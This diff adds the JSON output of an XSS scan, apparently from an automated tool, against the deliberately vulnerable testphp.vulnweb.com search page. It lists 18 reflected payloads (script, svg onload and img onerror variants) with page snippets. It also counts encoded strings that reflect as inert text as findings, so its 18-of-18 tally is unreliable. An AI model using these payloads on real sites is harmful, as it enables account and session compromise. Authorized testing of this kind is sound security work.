@@ -1,0 +1,181 @@
+{
+  "target": "http://testphp.vulnweb.com/search.php?test=query",
+  "params_tested": [
+    "searchFor"
+  ],
+  "precheck": {
+    "searchFor": {
+      "reflected": true,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: __XSSAI_MARKER_0ab1b5abab2e__</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "url": "http://testphp.vulnweb.com/search.php?test=query",
+      "status": 200
+    }
+  },
+  "num_tests_executed": 18,
+  "num_findings": 18,
+  "findings": [
+    {
+      "param": "searchFor",
+      "payload": "<script>alert(1)</script>",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: <script>alert(1)</script></h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "script"
+    },
+    {
+      "param": "searchFor",
+      "payload": "&lt;script&gt;alert(1)&lt;/script&gt;",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: &lt;script&gt;alert(1)&lt;/script&gt;</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "%3Cscript%3Ealert%281%29%3C%2Fscript%3E",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: %3Cscript%3Ealert%281%29%3C%2Fscript%3E</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "%3Cscript%3Ealert(1)%3C/script%3E",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: %3Cscript%3Ealert(1)%3C/script%3E</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "<script>console.log(1)</script>",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: <script>console.log(1)</script></h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "script"
+    },
+    {
+      "param": "searchFor",
+      "payload": "\"><svg/onload=alert(1)>",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: \"><svg/onload=alert(1)></h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "&quot;&gt;&lt;svg/onload=alert(1)&gt;",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: &quot;&gt;&lt;svg/onload=alert(1)&gt;</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "%22%3E%3Csvg%2Fonload%3Dalert%281%29%3E",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: %22%3E%3Csvg%2Fonload%3Dalert%281%29%3E</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "\"%3E%3Csvg/onload=alert(1)%3E",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: \"%3E%3Csvg/onload=alert(1)%3E</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "Ij48c3ZnL29ubG9hZD1hbGVydCgxKT4=",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: Ij48c3ZnL29ubG9hZD1hbGVydCgxKT4=</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "\"><svg/onload=console.log(1)>",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: \"><svg/onload=console.log(1)></h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "<img src=x onerror=alert(1)>",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: <img src=x onerror=alert(1)></h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "&lt;img src=x onerror=alert(1)&gt;",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: &lt;img src=x onerror=alert(1)&gt;</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "%3Cimg+src%3Dx+onerror%3Dalert%281%29%3E",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: %3Cimg+src%3Dx+onerror%3Dalert%281%29%3E</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "%3Cimg src=x onerror=alert(1)%3E",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: %3Cimg src=x onerror=alert(1)%3E</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPg==",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPg==</h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    },
+    {
+      "param": "searchFor",
+      "payload": "<img src=x onerror=console.log(1)>",
+      "reflected": true,
+      "dom": false,
+      "stored": false,
+      "snippet": "begin content -->\n<!-- InstanceBeginEditable name=\"content_rgn\" -->\n<div id=\"content\">\n\t<h2 id='pageName'>searched for: <img src=x onerror=console.log(1)></h2></div>\n<!-- InstanceEndEditable -->\n<!--end content -->\n\n<div id=\"navBar\"> \n  <div id=\"search\"> \n    <form action=\"",
+      "context": "comment"
+    }
+  ],
+  "notes": "Authorized testing only. Keep COA on file."
+}
